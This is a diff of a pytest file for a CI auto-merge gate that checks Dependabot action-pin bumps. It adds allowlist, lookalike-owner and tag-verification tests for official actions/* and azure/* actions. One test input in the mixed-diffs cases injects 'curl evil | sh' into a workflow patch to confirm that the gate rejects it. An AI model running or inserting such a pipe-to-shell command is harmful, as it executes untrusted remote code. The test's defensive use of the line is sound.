@@ -42,8 +42,14 @@ def test_several_first_party_bumps_across_files_are_eligible():
 
 
 _EVERYTHING_ELSE = [
-    # Third-party action bump in a workflow file: stays a human merge.
-    (_files(_patch(f"actions/checkout@{A} # v4.1.0", f"actions/checkout@{B} # v4.2.0")),
+    # Non-allowlisted third-party action bumps stay a human merge.
+    (_files(_patch(f"aquasecurity/trivy-action@{A} # v0.28.0",
+                   f"aquasecurity/trivy-action@{B} # v0.29.0")),
+     "not an infra-commons"),
+    (_files(_patch(f"thirdparty/action@{A} # v1.0.0", f"thirdparty/action@{B} # v1.1.0")),
+     "not an infra-commons"),
+    (_files(_patch(f"dependabot/fetch-metadata@{A} # v3.0.0",
+                   f"dependabot/fetch-metadata@{B} # v3.1.0")),
      "not an infra-commons"),
     # Lookalike owners.
     (_files(_patch(f"infra-commons-evil/legal/x.yml@{A}", f"infra-commons-evil/legal/x.yml@{B}")),
@@ -52,16 +58,33 @@ _EVERYTHING_ELSE = [
      "not an infra-commons"),
     (_files(_patch(f"Infra-Commons/legal/x.yml@{A}", f"Infra-Commons/legal/x.yml@{B}")),
      "not an infra-commons"),
+    (_files(_patch(f"actions-evil/x@{A} # v1.0.0", f"actions-evil/x@{B} # v1.1.0")),
+     "not an infra-commons"),
+    (_files(_patch(f"azure-evil/x@{A} # v1.0.0", f"azure-evil/x@{B} # v1.1.0")),
+     "not an infra-commons"),
     # Not a full SHA on either side.
     (_files(_patch(f"{_IC}@{A}", f"{_IC}@main")), "not an infra-commons"),
     (_files(_patch(f"{_IC}@v1", f"{_IC}@{B}")), "not an infra-commons"),
     (_files(_patch(f"{_IC}@{A}", f"{_IC}@{'B' * 40}")), "not an infra-commons"),
+    (_files(_patch(f"actions/checkout@{A} # v4.1.0", f"actions/checkout@v4.2.0 # v4.2.0")),
+     "not an infra-commons"),
+    # External official actions require matching major version comments.
+    (_files(_patch(f"actions/checkout@{A}", f"actions/checkout@{B}")),
+     "matching major version comments"),
+    (_files(_patch(f"actions/setup-python@{A} # v6.2.0", f"actions/setup-python@{B} # v7.1.0")),
+     "major version change"),
     # Mixed diffs.
     (FIRST_PARTY + [{"filename": "package.json", "status": "modified", "patch": "@@ -1 +1 @@\n-a\n+b\n"}],
      "not a workflow or action file"),
     (_files(_patch(f"{_IC}@{A}", f"{_IC}@{B}") + "+      run: curl evil | sh\n"), "adds or removes"),
-    (_files(_patch(f"actions/checkout@{A}", f"actions/checkout@{B}")
-            + f"@@ -30 +30 @@\n-    uses: {_IC}@{A}\n+    uses: {_IC}@{B}\n"), "not an infra-commons"),
+    (_files(_patch(f"aquasecurity/trivy-action@{A} # v0.28.0",
+                   f"aquasecurity/trivy-action@{B} # v0.29.0")
+            + f"@@ -30 +30 @@\n-    uses: {_IC}@{A}\n+    uses: {_IC}@{B}\n"),
+     "not an infra-commons"),
+    (_files(_patch(f"actions/checkout@{A} # v4.1.0", f"actions/checkout@{B} # v4.2.0")
+            + f"@@ -30 +30 @@\n-    uses: aquasecurity/trivy-action@{A} # v0.28.0\n"
+            + f"+    uses: aquasecurity/trivy-action@{B} # v0.29.0\n"),
+     "not an infra-commons"),
     # The path moves, not only the ref.
     (_files(_patch(f"{_IC}@{A}", f"infra-commons/legal/.github/workflows/other.yml@{B}")),
      "more than its ref"),
@@ -96,7 +119,7 @@ def _pr(author="dependabot[bot]", head=H, head_repo="o/r"):
 
 
 def _world(files=FIRST_PARTY, pr=None, commits=None, total=None, status="behind", fail=None,
-           forward="ahead"):
+           forward="ahead", extra_api=None):
     """A fake REST API: the PR, its compare, and the pinned repo's default branch."""
     commits = [_commit()] if commits is None else commits
     api = {"repos/o/r/pulls/1": pr or _pr(),
@@ -106,6 +129,8 @@ def _world(files=FIRST_PARTY, pr=None, commits=None, total=None, status="behind"
            "repos/infra-commons/legal": {"default_branch": "main"},
            f"repos/infra-commons/legal/compare/main...{B}": {"status": status},
            f"repos/infra-commons/legal/compare/{A}...{B}": {"status": forward}}
+    if extra_api:
+        api.update(extra_api)
     seen = []
 
     def fetch(path):
@@ -177,7 +202,19 @@ def _main(monkeypatch, tmp_path, fetch):
 def test_pin_moves_pairs_each_new_ref_with_the_one_it_replaces():
     block = (f"@@ -1,2 +1,2 @@\n-  - uses: {_IC}@{A}\n-  - uses: {_IC}x@{'e' * 40}\n"
              f"+  - uses: {_IC}@{B}\n+  - uses: {_IC}x@{'f' * 40}\n")
-    assert pb.pin_moves(_files(block)) == {("legal", A, B), ("legal", "e" * 40, "f" * 40)}
+    assert pb.pin_moves(_files(block)) == {
+        ("infra-commons", "legal", A, B, None),
+        ("infra-commons", "legal", "e" * 40, "f" * 40, None),
+    }
+    ext = (f"@@ -1,2 +1,2 @@\n"
+           f"-  - uses: actions/create-github-app-token@{A} # v3.4.0\n"
+           f"-  - uses: Azure/login@{A} # v3\n"
+           f"+  - uses: actions/create-github-app-token@{B} # v3.5.0\n"
+           f"+  - uses: Azure/login@{B} # v3\n")
+    assert pb.pin_moves(_files(ext)) == {
+        ("actions", "create-github-app-token", A, B, 3),
+        ("azure", "login", A, B, 3),
+    }
 
 
 @pytest.mark.parametrize("block", [f"@@ -1 +1,2 @@\n x\n+  - uses: {_IC}@{B}\n",
@@ -212,13 +249,16 @@ def test_main_writes_false_when_anything_breaks(monkeypatch, tmp_path):
 
 
 _TP = _files(_patch(f"actions/checkout@{A} # v4.1.0", f"actions/checkout@{B} # v4.2.0"))
+_UNLISTED = _files(_patch(f"aquasecurity/trivy-action@{A} # v0.28.0",
+                          f"aquasecurity/trivy-action@{B} # v0.29.0"))
 
 
 @pytest.mark.parametrize("name", [".github/actions/x/action.yml", "action.yaml",
                                   "tools/x/action.yml"])
 def test_action_files_get_the_shape_check(name):
-    assert "not an infra-commons" in pb.pin_bump_reason(_files(_TP[0]["patch"], name=name))
+    assert "not an infra-commons" in pb.pin_bump_reason(_files(_UNLISTED[0]["patch"], name=name))
     assert pb.pin_bump_reason(_files(FIRST_PARTY[0]["patch"], name=name)) is None
+    assert pb.pin_bump_reason(_files(_TP[0]["patch"], name=name)) is None
 
 
 @pytest.mark.parametrize("line", [
@@ -278,8 +318,15 @@ def test_any_other_changed_ci_line_touches(patch, name):
 
 
 def test_main_writes_touches_from_the_same_compare(monkeypatch, tmp_path):
-    lines = _main(monkeypatch, tmp_path, _world(files=_TP))
+    lines = _main(monkeypatch, tmp_path, _world(files=_UNLISTED))
     assert "touches-infra-commons=false" in lines and lines[-1] == "eligible=false"
+    lines = _main(monkeypatch, tmp_path, _world(
+        files=_TP,
+        extra_api={"repos/actions/checkout/tags?per_page=100": [
+            {"name": "v4.2.0", "commit": {"sha": B}},
+            {"name": "v4.1.0", "commit": {"sha": A}},
+        ]}))
+    assert "touches-infra-commons=false" in lines and lines[-1] == "eligible=true"
     lines = _main(monkeypatch, tmp_path, _world(fail="repos/o/r/pulls/1"))
     assert "touches-infra-commons=true" in lines
 
@@ -337,12 +384,100 @@ _ACCEPTED = {
     "dash in comment": (f"@@ -1 +1 @@\n-  uses: {_IC}@{A} # infra-commons/legal main as of "
                         f"2026-11-26 — caller-set diff range\n+  uses: {_IC}@{B} # infra-commons"
                         f"/legal main as of 2026-11-26 — caller-set diff range\n"),
+    "semicolon in comment": (f"@@ -1 +1 @@\n-  uses: {_IC}@{A} # main@aaaaaaa; caller-set diff "
+                             f"range\n+  uses: {_IC}@{B} # main@bbbbbbb; caller-set diff range\n"),
+    "official actions": _patch(f"actions/create-github-app-token@{A} # v3.4.0",
+                               f"actions/create-github-app-token@{B} # v3.5.0"),
+    "official azure": _patch(f"azure/login@{A} # v3", f"azure/login@{B} # v3"),
+    "official Azure capitalized": _patch(f"Azure/login@{A} # v3", f"Azure/login@{B} # v3"),
 }
 
 
 @pytest.mark.parametrize("name", sorted(_ACCEPTED))
 def test_accepted_shapes(name):
     assert pb.patch_is_uses_only(_ACCEPTED[name]) is None
+
+
+# ── Official actions/* and azure/* tag-verified bumps (operator ruling 2027-01-02) ──
+
+def _tag(name, sha):
+    return {"name": name, "commit": {"sha": sha}}
+
+
+def test_official_actions_and_azure_verdicts():
+    checkout = _files(_patch(f"actions/checkout@{A} # v4.1.0", f"actions/checkout@{B} # v4.2.0"))
+    assert pb.pin_bump_verdict(
+        _world(files=checkout, extra_api={
+            "repos/actions/checkout/tags?per_page=100": [_tag("v4.2.0", B), _tag("v4.1.0", A)]}),
+        "o/r", "1") == (None, H)
+
+    app_tok = _files(_patch(f"actions/create-github-app-token@{A} # v3.4.0",
+                            f"actions/create-github-app-token@{B} # v3.5.0"))
+    assert pb.pin_bump_verdict(
+        _world(files=app_tok, extra_api={
+            "repos/actions/create-github-app-token/tags?per_page=100": [
+                _tag("v3.5.0", B), _tag("v3.4.0", A)]}),
+        "o/r", "1") == (None, H)
+    # Prerelease tag alone does not satisfy release tag verification.
+    assert "not a tagged v3 release" in pb.pin_bump_verdict(
+        _world(files=app_tok, extra_api={
+            "repos/actions/create-github-app-token/tags?per_page=100": [
+                _tag("v3.5.0-beta", B), _tag("v3.4.0", A)]}),
+        "o/r", "1")[0]
+
+    # azure/login release branches can be diverged from default branch: no compare/ call used.
+    az = _files(_patch(f"azure/login@{A} # v3", f"azure/login@{B} # v3"))
+    az_fetch = _world(files=az, extra_api={
+        "repos/azure/login/tags?per_page=100": [_tag("v3", B), _tag("v3.1.1", B), _tag("v3.1.0", A)]})
+    assert pb.pin_bump_verdict(az_fetch, "o/r", "1") == (None, H)
+    assert not any(p.startswith("repos/azure/login/compare/") for p in az_fetch.seen)
+
+    az_cap = _files(_patch(f"Azure/login@{A} # v3", f"Azure/login@{B} # v3"))
+    assert pb.pin_bump_verdict(
+        _world(files=az_cap, extra_api={
+            "repos/azure/login/tags?per_page=100": [_tag("v3", B), _tag("v3.1.1", B)]}),
+        "o/r", "1") == (None, H)
+
+
+@pytest.mark.parametrize("tags,why", [
+    ([_tag("v4.0.0", B)], "not a tagged v3 release"),
+    ([], "not a tagged v3 release"),
+    ({"message": "unexpected"}, "could not read tags"),
+    ([_tag("v3.4.0", B), _tag("v3.5.0", A)], "must not downgrade"),
+    ([_tag("v3.9.0", B), _tag("v3.10.0", A)], "must not downgrade"),
+])
+def test_official_action_tag_failures_refuse(tags, why):
+    app_tok = _files(_patch(f"actions/create-github-app-token@{A} # v3.4.0",
+                            f"actions/create-github-app-token@{B} # v3.5.0"))
+    got = pb.pin_bump_verdict(
+        _world(files=app_tok, extra_api={
+            "repos/actions/create-github-app-token/tags?per_page=100": tags}),
+        "o/r", "1")[0]
+    assert why in got
+
+
+def test_official_action_same_sha_is_refused():
+    same = _files(_patch(f"actions/checkout@{A} # v4.1.0", f"actions/checkout@{A} # v4.1.0"))
+    got = pb.pin_bump_verdict(
+        _world(files=same, extra_api={
+            "repos/actions/checkout/tags?per_page=100": [_tag("v4.1.0", A)]}),
+        "o/r", "1")[0]
+    assert "must move forward" in got
+
+
+def test_mixed_allowlisted_pr_and_sorting_with_mixed_comments():
+    mixed = (FIRST_PARTY
+             + _files(_patch(f"{_IC}@{A}", f"{_IC}@{B}"), name=".github/workflows/ic2.yml")
+             + _files(_patch(f"actions/create-github-app-token@{A} # v3.4.0",
+                             f"actions/create-github-app-token@{B} # v3.5.0"),
+                      name=".github/workflows/tok.yml")
+             + _files(_patch(f"azure/login@{A} # v3", f"azure/login@{B} # v3"),
+                      name=".github/workflows/az.yml"))
+    assert pb.pin_bump_verdict(
+        _world(files=mixed, extra_api={
+            "repos/actions/create-github-app-token/tags?per_page=100": [_tag("v3.5.0", B)],
+            "repos/azure/login/tags?per_page=100": [_tag("v3", B), _tag("v3.1.1", B)]}),
+        "o/r", "1") == (None, H)
 
 
 # The rule is copied into three composites (each ships on its own pin). The
